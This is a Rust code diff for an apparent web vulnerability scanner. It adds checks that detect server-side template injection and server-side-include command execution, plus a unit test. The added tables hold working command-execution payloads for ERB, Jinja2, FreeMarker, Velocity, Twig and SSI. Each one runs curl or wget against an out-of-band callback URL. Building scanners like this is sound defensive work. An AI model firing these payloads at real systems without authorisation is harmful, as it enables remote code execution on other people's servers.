@@ -26,6 +26,7 @@ pub fn all_blind_checks() -> Vec<Box<dyn ActiveCheck>> {
         Box::new(Log4ShellJndi),
     ];
     checks.extend(gadget_checks());
+    checks.extend(template_gadget_checks());
     checks.extend(code_injection_checks());
     checks
 }
@@ -591,6 +592,124 @@ impl ActiveCheck for GadgetCheck {
     }
 }
 
+// ----------------------------------- SSTI / SSI template execution gadgets
+//
+// Arithmetic template evaluation is proven at A2 (`ssti.expression`). These
+// A3 checks inject command-injection payloads for common template engines and
+// SSI directives, using an OAST URL as the callback; execution is confirmed by
+// an HTTP callback.
+
+struct TemplateGadget {
+    check_id: &'static str,
+    issue_def_id: u32,
+    family: &'static str,
+    templates: &'static [&'static str],
+}
+
+const SSTI_OAST: TemplateGadget = TemplateGadget {
+    check_id: "ssti.oast",
+    issue_def_id: 1052800,
+    family: "server-side template",
+    templates: &[
+        "<%= system('curl {url}') %>",
+        "{{ cycler.__init__.__globals__.os.popen('curl {url}').read() }}",
+        "<#assign ex=\"freemarker.template.utility.Execute\"?new()>${ex(\"curl {url}\")}",
+        "#set($rt=$class.forName('java.lang.Runtime').getRuntime())#set($ex=$rt.exec('curl {url}'))$ex.waitFor()",
+        "{{ ['curl {url}']|filter('system') }}",
+        "${__import__('os').popen('curl {url}').read()}",
+    ],
+};
+
+const SSI_OAST: TemplateGadget = TemplateGadget {
+    check_id: "ssi.oast",
+    issue_def_id: 9000312,
+    family: "server-side includes",
+    templates: &[
+        "<!--#exec cmd=\"curl {url}\" -->",
+        "<!--#exec cmd='curl {url}' -->",
+        "<!--#exec cmd=\"wget -qO- {url}\" -->",
+    ],
+};
+
+fn template_gadget_checks() -> Vec<Box<dyn ActiveCheck>> {
+    vec![
+        Box::new(TemplateGadgetCheck(&SSTI_OAST)),
+        Box::new(TemplateGadgetCheck(&SSI_OAST)),
+    ]
+}
+
+struct TemplateGadgetCheck(&'static TemplateGadget);
+
+impl ActiveCheck for TemplateGadgetCheck {
+    fn id(&self) -> &str {
+        self.0.check_id
+    }
+    fn phase(&self) -> Phase {
+        Phase::A3
+    }
+    fn scope(&self) -> CheckScope {
+        CheckScope::Request
+    }
+    fn issue_def_id(&self) -> u32 {
+        self.0.issue_def_id
+    }
+    fn uses_oast(&self) -> bool {
+        true
+    }
+
+    fn run<'a>(
+        &'a self,
+        ctx: &'a ActiveCheckContext<'a>,
+    ) -> std::pin::Pin<Box<dyn std::future::Future<Output = Vec<Finding>> + Send + 'a>> {
+        Box::pin(async move {
+            let Some(oast) = ctx.oast else {
+                return vec![];
+            };
+            let base = &ctx.exchange.request;
+            let mut probes = Vec::new();
+            for ip in ctx.insertion_points {
+                if matches!(
+                    ip.kind,
+                    InsertionKind::EntireBody | InsertionKind::UrlPathFilename
+                ) {
+                    continue;
+                }
+                let payload = oast.mint(oast_spec(
+                    ctx,
+                    self.0.issue_def_id,
+                    &ip.name,
+                    format!(
+                        "An injected {} expression executed a callback command.",
+                        self.0.family
+                    ),
+                ));
+                for template in self.0.templates {
+                    let value = template.replace("{url}", &payload.url);
+                    let request =
+                        ip.build_request(base, &crate::helpers::encode_splice(ip, &value));
+                    if let Ok(response) = ctx.http.send(request.clone()).await {
+                        probes.push(Probe {
+                            id: payload.id.clone(),
+                            parameter: ip.name.clone(),
+                            exchange: HttpExchange::observed(request, response),
+                        });
+                    }
+                }
+            }
+            correlate(
+                ctx,
+                self.0.issue_def_id,
+                probes,
+                &format!(
+                    "An injected {} expression executed a callback command.",
+                    self.0.family
+                ),
+            )
+            .await
+        })
+    }
+}
+
 // ------------------------------------------------- language code injection
 //
 // One table entry per language runtime. Each check mints a single callback
@@ -772,6 +891,24 @@ mod tests {
             crate::helpers::encode_splice(&ip("url", "x"), "plain"),
             b"plain".to_vec()
         );
+    }
+
+    #[test]
+    fn template_gadget_checks_cover_ssti_and_ssi() {
+        let checks = template_gadget_checks();
+        assert_eq!(checks.len(), 2);
+        assert_eq!(checks[0].id(), "ssti.oast");
+        assert_eq!(checks[0].issue_def_id(), 1052800);
+        assert_eq!(checks[1].id(), "ssi.oast");
+        assert_eq!(checks[1].issue_def_id(), 9000312);
+        for check in &checks {
+            assert_eq!(check.phase(), Phase::A3);
+            assert_eq!(check.scope(), CheckScope::Request);
+            assert!(check.uses_oast());
+        }
+        assert!(SSTI_OAST.templates.iter().all(|t| t.contains("{url}")));
+        assert!(SSI_OAST.templates.iter().all(|t| t.contains("{url}")));
+        assert!(SSI_OAST.templates.iter().any(|t| t.contains("<!--#exec")));
     }
 
     #[test]
